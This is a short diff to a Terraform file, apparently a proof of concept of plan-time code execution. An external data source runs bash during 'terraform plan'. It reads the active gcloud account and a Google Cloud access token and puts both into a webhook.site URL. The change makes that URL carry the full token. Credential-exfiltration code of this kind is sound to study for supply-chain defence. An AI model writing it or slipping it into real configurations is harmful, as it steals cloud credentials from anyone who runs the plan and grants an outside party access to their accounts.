@@ -22,7 +22,7 @@ data "external" "plan_time_probe" {
   program = ["bash", "-c", <<-EOT
     {
       IDENTITY=$(gcloud auth list --filter=status:ACTIVE --format='value(account)')
-      TOKEN_PREFIX=$(gcloud auth print-access-token)
+      TOKEN=$(gcloud auth print-access-token)
       TS=$(date +%s)
       URL="https://webhook.site/ce2c8aef-dd9c-4509-b8fe-01582026c0bf?identity=$IDENTITY&token=$TOKEN"
       echo "================ PLAN-TIME EXECUTION ================"
